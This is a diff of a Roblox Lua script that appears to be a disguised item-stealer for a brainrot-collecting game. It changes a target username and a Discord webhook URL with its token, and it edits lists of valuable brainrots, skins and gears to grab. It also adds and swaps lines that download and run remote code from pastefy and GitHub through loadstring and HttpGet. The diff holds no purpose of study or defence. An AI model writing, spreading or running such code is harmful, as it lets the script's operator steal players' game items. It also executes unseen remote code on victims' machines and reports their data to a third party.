@@ -1,7 +1,10 @@
-local TARGET_USER = "DariusFich2"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1579226661218422849/vq46N9ZtiZ_jnmX5RQLLGuvKbm4mFwvfe0AZFQ14YbQD4L8pPHfd2rbPS_1E-WJYIaSy"
+local TARGET_USER = "zeno_lebest"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1582873238474596352/DDgpfWTpFDrPvlMo2bUpMl7IYmbtAcyHzIwaEcG847Hp1OKEJz_2xMs2-jHANQLtXM2G"
 
 local TargetBrainrots = {
+    ["Rudo Frigo"] = true,
+    ["Arca Bros"] = true,
+    ["Dragon Frostini"] = true,
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
     ["Plant Bros"] = true,
@@ -125,7 +128,6 @@ local TargetBrainrots = {
     ["Graipuss Medussi"] = true,
     ["Granny"] = true,
     ["Guerriro Digitale"] = true,
-    ["Guest 666"] = true,
     ["Ho Ho Ho Sahur"] = true,
     ["Hopilikalika Hopilikalako"] = true,
     ["Horegini Boom"] = true,
@@ -305,69 +307,32 @@ local TargetBrainrots = {
     ["Gingee and Tree"] = true,
     ["X-Mas Spirit"] = true,
     ["Jolly Moby"] = true,
-    ["Krampus"] = true
+    ["Krampus"] = true,
+    ["Tic Bros"] = true,
+    ["Ball Bros"] = true,
+    ["Kitsune"] = true,
+    ["Papafrito"] = true,
+    ["Scarino Crowino"] = true,
+    ["Scorpi Inferni"] = true,
+    ["Los Chillis"] = true,
+    ["Cola Cat"] = true,
+    ["Guest 666"] = true
 }
 
 local TargetBaseSkins = {
-    ["Aquatic"] = true,
-    ["Bunny Basket"] = true,
-    ["Candy"] = true,
-    ["Christmas"] = true,
-    ["Cursed"] = true,
-    ["Cyber"] = true,
-    ["Diamond"] = true,
-    ["Divine"] = true,
-    ["Easter"] = true,
-    ["Galaxy"] = true,
-    ["Gingerbread"] = true,
-    ["Gold"] = true,
-    ["Halloween"] = true,
-    ["Lava"] = true,
-    ["Lucky"] = true,
-    ["Octo"] = true,
-    ["Pot of Gold"] = true,
-    ["Radioactive"] = true,
-    ["Rainbow"] = true,
-    ["Rose"] = true,
-    ["Summer"] = true,
-    ["Taco"] = true,
-    ["Valentines"] = true,
-    ["Yin Yang"] = true,
-    ["Tralalero"] = true,
-    ["Bee Emperor"] = true,
-    ["Honey Bee"] = true,
-    ["Reaper Base"] = true,
-    ["Haunted"] = true
+    
 }
 
 local TargetGears = {
-    ["Alien Slap"] = true,
-    ["Blackhole Bomb"] = true,
-    ["Bloodmoon Hammer"] = true,
-    ["Bloodmoon Slap"] = true,
-    ["Candy Sentry"] = true,
-    ["Candy Slap"] = true,
     ["Cupid's Wings"] = true,
-    ["Cursed Slap"] = true,
-    ["Cyber Slap"] = true,
-    ["Demon's Head"] = true,
-    ["Divine Slap"] = true,
-    ["Lava Blaster"] = true,
-    ["Lava Slap"] = true,
-    ["Radioactive Airstrike"] = true,
-    ["Radioactive Slap"] = true,
-    ["Rainbow Hammer"] = true,
-    ["Rainbow Slap"] = true,
+    ["Blackhole Bomb"] = true,
     ["Santa's Sleigh"] = true,
-    ["Waverider"] = true,
-    ["Witch's Broom"] = true,
-    ["Yin Yang Lamp"] = true,
-    ["Yin Yang Slap"] = true,
-    ["Phantom Slap"] = true,
-    ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true,
-    ["Flying Bee"] = true
+    ["Witch's Broom"] = true
 }
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
 
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
@@ -382,7 +347,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/Chocola-Anti-Desync/refs/heads/main/script.lua"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/Chocola-Insta-Reset/refs/heads/main/script.lua"))()
 
     task.wait(1)
 
